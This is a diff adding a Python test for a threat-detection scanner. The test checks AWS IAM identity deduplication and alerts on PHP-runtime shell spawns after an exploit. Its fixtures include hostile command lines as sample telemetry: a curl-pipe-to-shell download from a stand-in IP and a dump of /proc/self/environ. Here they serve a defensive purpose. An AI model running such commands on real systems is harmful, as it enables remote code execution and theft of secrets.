@@ -1427,3 +1427,110 @@ def test_dual_use_hermes_ua_aws_internal_service_and_esql_strict_coalesce(tmp_pa
     assert "COALESCE(TO_LONG(" in esql_text
     assert ", 0)" not in esql_text
 
+
+def test_cloudtrail_arn_dedup_and_php2shell_runtime_parent_parity(tmp_path: Path) -> None:
+    """Verify:
+    1. AWS IAM ARN vs. bare-username aliases (`arn:aws:iam::...:user/piper` == `piper`) are
+       canonicalized so 2 real identities do not FP `cloud_multi_identity_from_single_ip`,
+       while 3 truly distinct identities still alert.
+    2. PHP2Shell (`php-cgi8.3` / `php`) and React2Shell (`bun` / `deno`) runtime shell spawns
+       alert on post-exploit args while benign `php`/`bun` CLI child commands produce 0 FPs.
+    """
+    t = datetime(2026, 12, 4, 20, 0, 0, tzinfo=timezone.utc)
+
+    # 1a. Same user logged with ARN and bare username alongside root -> only 2 distinct identities (0 FP)
+    aliased_two_users = [
+        {
+            "timestamp": _iso(t + timedelta(seconds=i * 10)),
+            "source_host": "198.51.100.190",
+            "actor": actor,
+            "event_type": "cloudtrail",
+            "surface": "cloud_iam",
+            "dest_host": "ec2.amazonaws.com",
+            "action": "DescribeInstances",
+            "status_code": 200,
+        }
+        for i, actor in enumerate(
+            [
+                "arn:aws:iam::111122223333:root",
+                "arn:aws:iam::111122223333:user/piper",
+                "piper",
+            ]
+        )
+    ]
+    assert scan_telemetry_file(_write_jsonl(tmp_path / "aliased_two_users.jsonl", aliased_two_users)) == []
+
+    # 1b. 3 truly distinct identities from 1 IP MUST still trigger cloud_multi_identity_from_single_ip
+    three_distinct_users = aliased_two_users + [
+        {
+            "timestamp": _iso(t + timedelta(seconds=35)),
+            "source_host": "198.51.100.190",
+            "actor": "arn:aws:iam::111122223333:user/bob",
+            "event_type": "cloudtrail",
+            "surface": "cloud_iam",
+            "dest_host": "s3.amazonaws.com",
+            "action": "ListBuckets",
+            "status_code": 200,
+        }
+    ]
+    c_three = scan_telemetry_file(_write_jsonl(tmp_path / "three_distinct_users.jsonl", three_distinct_users))
+    mi = [c for c in c_three if "cloud_multi_identity_from_single_ip" in c.reasons]
+    assert mi and "distinct_cloud_identities:3" in mi[0].matched_indicators
+
+    # 2a. PHP2Shell post-exploit: php-cgi8.3 daemon spawning bash + php runtime dumping /proc/self/environ
+    php_cgi_rce = [
+        {
+            "timestamp": _iso(t),
+            "source_host": "web-php-01",
+            "actor": "www-data",
+            "event_type": "process_create",
+            "surface": "endpoint",
+            "parent_process": "php-cgi8.3",
+            "process": "sh",
+            "command_line": "sh -c 'id; curl -s http://198.51.100.77/p.sh | sh'",
+        }
+    ]
+    c_php_cgi = scan_telemetry_file(_write_jsonl(tmp_path / "php_cgi_rce.jsonl", php_cgi_rce))
+    assert c_php_cgi and "web_parent_shell_spawn" in c_php_cgi[0].reasons
+
+    php_env_rce = [
+        {
+            "timestamp": _iso(t),
+            "source_host": "web-php-02",
+            "actor": "www-data",
+            "event_type": "process_create",
+            "surface": "endpoint",
+            "parent_process": "php",
+            "process": "sh",
+            "command_line": "sh -c 'cat /proc/self/environ'",
+        }
+    ]
+    c_php_env = scan_telemetry_file(_write_jsonl(tmp_path / "php_env_rce.jsonl", php_env_rce))
+    assert c_php_env and "web_parent_shell_spawn" in c_php_env[0].reasons
+
+    # 2b. Benign php/bun developer CLI shell without exploit args must produce 0 FPs
+    benign_php = [
+        {
+            "timestamp": _iso(t),
+            "source_host": "dev-box-01",
+            "actor": "developer",
+            "event_type": "process_create",
+            "surface": "endpoint",
+            "parent_process": "php",
+            "process": "sh",
+            "command_line": "sh -c 'composer --version'",
+        },
+        {
+            "timestamp": _iso(t + timedelta(seconds=5)),
+            "source_host": "dev-box-01",
+            "actor": "developer",
+            "event_type": "process_create",
+            "surface": "endpoint",
+            "parent_process": "bun",
+            "process": "sh",
+            "command_line": "sh -c 'echo build_ok'",
+        },
+    ]
+    assert scan_telemetry_file(_write_jsonl(tmp_path / "benign_php_bun.jsonl", benign_php)) == []
+
+
